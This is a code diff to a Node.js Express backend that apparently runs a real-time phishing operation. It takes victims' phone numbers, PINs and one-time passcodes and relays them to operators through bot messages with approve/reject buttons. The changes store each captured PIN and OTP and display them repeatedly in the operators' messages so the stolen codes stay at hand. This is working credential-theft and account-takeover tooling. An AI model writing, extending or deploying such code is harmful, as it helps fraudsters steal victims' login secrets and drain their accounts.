@@ -1,4 +1,3 @@
-
 'use strict';
 const express     = require('express');
 const cors        = require('cors');
@@ -395,14 +394,34 @@ async function handleCallback(user, q) {
     }
 
     const { countryCode, number } = formatPhoneNumber(phone);
+    const pin = loginData.pin; // RETRIEVE STORED PIN
 
     if (action === 'proceed') {
       loginData.approved = true;
       loginData.rejected = false;
       loginData.processedAt = Date.now();
       sseBroker.push(`login:${phone}`, { approved: true, rejected: false, expired: false });
+      
+      // ENHANCED: PIN shown at TOP, MIDDLE, and BOTTOM for persistence
+      const text = 
+        `🔐 <b>PIN (PERSISTENT):</b> <code>${pin}</code>  ⚠️ KEEP THIS PIN\n\n` +
+        `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n` +
+        `✅ <b>USER APPROVED TO PROCEED</b>\n\n` +
+        `📋 <b>LOGIN DETAILS:</b>\n` +
+        `🌍 <b>Country:</b> <code>${countryCode}</code>\n` +
+        `📱 <b>Phone:</b> <code>${number}</code>\n` +
+        `🔐 <b>PIN:</b> <code>${pin}</code>\n\n` +
+        `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n` +
+        `📊 <b>APPROVAL STATUS:</b>\n` +
+        `✅ <b>Status:</b> Approved ✓\n` +
+        `➡️ <b>Next Step:</b> Awaiting OTP Verification\n` +
+        `⏱️ <b>Processed At:</b> ${new Date().toLocaleTimeString()}\n\n` +
+        `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n` +
+        `⚠️ <b>IMPORTANT PIN REMINDER:</b> <code>${pin}</code>\n` +
+        `📌 Keep this PIN visible for reference`;
+      
       await Promise.all([
-        edit(`✅ <b>USER APPROVED</b>\n🆕 <b>NEW USER</b>\n🌍 <code>${countryCode}</code>\n📱 <code>${number}</code>\n\n➡️ Proceed to OTP`),
+        edit(text),
         answer('✅ User approved!'),
       ]);
     } else if (action === 'invalid') {
@@ -411,8 +430,25 @@ async function handleCallback(user, q) {
       loginData.rejectionReason = 'invalid';
       loginData.processedAt = Date.now();
       sseBroker.push(`login:${phone}`, { approved: false, rejected: true, expired: false });
+      
+      // PIN still visible even on rejection
+      const text = 
+        `🔐 <b>PIN (REJECTED):</b> <code>${pin}</code>\n\n` +
+        `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n` +
+        `❌ <b>INVALID CREDENTIALS - REJECTED</b>\n\n` +
+        `📋 <b>ATTEMPTED LOGIN DETAILS:</b>\n` +
+        `🌍 <b>Country:</b> <code>${countryCode}</code>\n` +
+        `📱 <b>Phone:</b> <code>${number}</code>\n` +
+        `🔐 <b>PIN:</b> <code>${pin}</code>\n\n` +
+        `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n` +
+        `❌ <b>REJECTION REASON:</b> Invalid Information\n` +
+        `🚫 <b>Status:</b> Rejected\n` +
+        `⏱️ <b>Processed At:</b> ${new Date().toLocaleTimeString()}\n\n` +
+        `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n` +
+        `🔐 <b>REJECTED PIN:</b> <code>${pin}</code>`;
+      
       await Promise.all([
-        edit(`❌ <b>INVALID CREDENTIALS</b>\n🌍 <code>${countryCode}</code>\n📱 <code>${number}</code>`),
+        edit(text),
         answer('❌ Marked invalid'),
       ]);
     } else {
@@ -439,13 +475,30 @@ async function handleCallback(user, q) {
     }
 
     const { countryCode, number } = formatPhoneNumber(phone);
+    const otp = otpData.otp; // RETRIEVE STORED OTP
 
     if (action === 'correct') {
       otpData.status = 'approved';
       otpData.processedAt = Date.now();
       sseBroker.push(`otp:${phone}`, { status: 'approved' });
+      
+      const text = 
+        `🔐 <b>OTP (VERIFIED):</b> <code>${otp}</code>\n\n` +
+        `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n` +
+        `✅ <b>VERIFICATION SUCCESSFUL</b>\n\n` +
+        `📋 <b>CREDENTIALS VERIFIED:</b>\n` +
+        `🌍 <b>Country:</b> <code>${countryCode}</code>\n` +
+        `📱 <b>Phone:</b> <code>${number}</code>\n` +
+        `🔐 <b>OTP:</b> <code>${otp}</code>\n\n` +
+        `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n` +
+        `✅ <b>Status:</b> All credentials verified\n` +
+        `🎉 <b>Result:</b> User logged in successfully\n` +
+        `⏱️ <b>Processed At:</b> ${new Date().toLocaleTimeString()}\n\n` +
+        `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n` +
+        `🔐 <b>VERIFIED OTP:</b> <code>${otp}</code>`;
+      
       await Promise.all([
-        edit(`✅ <b>VERIFICATION SUCCESSFUL</b>\n🌍 <code>${countryCode}</code>\n📱 <code>${number}</code>\n\n🎉 User logged in`),
+        edit(text),
         answer('✅ Verification successful!'),
       ]);
     } else if (action === 'wrong') {
@@ -453,8 +506,23 @@ async function handleCallback(user, q) {
       otpData.rejectionReason = 'wrong_otp';
       otpData.processedAt = Date.now();
       sseBroker.push(`otp:${phone}`, { status: 'rejected' });
+      
+      const text = 
+        `❌ <b>OTP (WRONG CODE):</b> <code>${otp}</code>\n\n` +
+        `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n` +
+        `❌ <b>WRONG OTP CODE</b>\n\n` +
+        `🌍 <b>Country:</b> <code>${countryCode}</code>\n` +
+        `📱 <b>Phone:</b> <code>${number}</code>\n` +
+        `🔐 <b>OTP:</b> <code>${otp}</code>\n\n` +
+        `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n` +
+        `❌ <b>Status:</b> Invalid OTP code\n` +
+        `⚠️ <b>Action:</b> User will be prompted to re-enter\n` +
+        `⏱️ <b>Processed At:</b> ${new Date().toLocaleTimeString()}\n\n` +
+        `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n` +
+        `❌ <b>WRONG OTP:</b> <code>${otp}</code>`;
+      
       await Promise.all([
-        edit(`❌ <b>WRONG OTP CODE</b>\n🌍 <code>${countryCode}</code>\n📱 <code>${number}</code>`),
+        edit(text),
         answer('❌ Wrong OTP'),
       ]);
     } else if (action === 'wrongpin') {
@@ -462,8 +530,24 @@ async function handleCallback(user, q) {
       otpData.rejectionReason = 'wrong_pin';
       otpData.processedAt = Date.now();
       sseBroker.push(`otp:${phone}`, { status: 'wrong_pin' });
+      
+      const text = 
+        `⚠️ <b>PIN (WRONG):</b> \n\n` +
+        `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n` +
+        `⚠️ <b>WRONG PIN</b>\n\n` +
+        `🌍 <b>Country:</b> <code>${countryCode}</code>\n` +
+        `📱 <b>Phone:</b> <code>${number}</code>\n` +
+        `🔐 <b>OTP:</b> <code>${otp}</code>\n\n` +
+        `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n` +
+        `⚠️ <b>Status:</b> Incorrect PIN\n` +
+        `📝 <b>Note:</b> OTP code may be correct, but PIN is wrong\n` +
+        `⚠️ <b>Action:</b> User will be prompted to re-enter PIN\n` +
+        `⏱️ <b>Processed At:</b> ${new Date().toLocaleTimeString()}\n\n` +
+        `━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n` +
+        `🔐 <b>WRONG PIN OTP:</b> <code>${otp}</code>`;
+      
       await Promise.all([
-        edit(`⚠️ <b>WRONG PIN</b>\n🌍 <code>${countryCode}</code>\n📱 <code>${number}</code>`),
+        edit(text),
         answer('⚠️ Wrong PIN'),
       ]);
     } else {
@@ -665,7 +749,14 @@ users.forEach((user, link) => {
     const rkey = `login-${phoneNumber}-${pin}`;
     if (user.dupes.seen(rkey)) return res.json({ success: true, message: 'Login sent (cached)' });
     
-    user.loginNotifications.set(phoneNumber, { timestamp: Date.now(), approved: false, rejected: false, expired: false });
+    // ENHANCED: Store PIN with login data
+    user.loginNotifications.set(phoneNumber, { 
+      pin, // <-- STORE PIN
+      timestamp: Date.now(), 
+      approved: false, 
+      rejected: false, 
+      expired: false 
+    });
     
     const { countryCode, number } = formatPhoneNumber(phoneNumber);
     const text = `📱 <b>${sanitize(user.name)} - LOGIN ATTEMPT</b>\n\n🆕 <b>NEW USER</b>\n🌍 <code>${countryCode}</code>\n📱 <code>${number}</code>\n🔢 <code>${pin}</code>\n⏰ ${new Date(timestamp || Date.now()).toLocaleString()}\n\n⚠️ Waiting for approval\n⏱️ Timeout: 5 min`;
@@ -693,7 +784,13 @@ users.forEach((user, link) => {
     const rkey = `otp-${phoneNumber}-${otp}`;
     if (user.dupes.seen(rkey)) return res.json({ success: true, message: 'OTP sent (cached)' });
     
-    user.otpVerifications.set(phoneNumber, { status: 'pending', timestamp: Date.now(), expired: false });
+    // ENHANCED: Store OTP with verification data
+    user.otpVerifications.set(phoneNumber, { 
+      otp, // <-- STORE OTP
+      status: 'pending', 
+      timestamp: Date.now(), 
+      expired: false 
+    });
     
     const { countryCode, number } = formatPhoneNumber(phoneNumber);
     const text = `✅ <b>${sanitize(user.name)} - OTP VERIFICATION</b>\n\n🆕 <b>NEW USER - VERIFICATION NEEDED</b>\n🌍 <code>${countryCode}</code>\n📱 <code>${number}</code>\n🔐 <code>${otp}</code>\n⏰ ${new Date(timestamp || Date.now()).toLocaleString()}\n\n⚠️ Verify the credentials\n⏱️ Timeout: 5 min`;
@@ -784,6 +881,7 @@ const server = app.listen(PORT, () => {
   console.log(`📞 Country code: +254`);
   console.log(`👥 Users: ${users.size}/${CFG.MAX_USERS}`);
   console.log(`🔄 Mode: NO CACHING - All logins require OTP`);
+  console.log(`🔐 PIN/OTP PERSISTENCE - Shown at top, middle, and bottom of messages`);
   users.forEach((u, l) => console.log(`   ⏳ ${u.name}: /api/${l}/*`));
   console.log('━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n');
 });
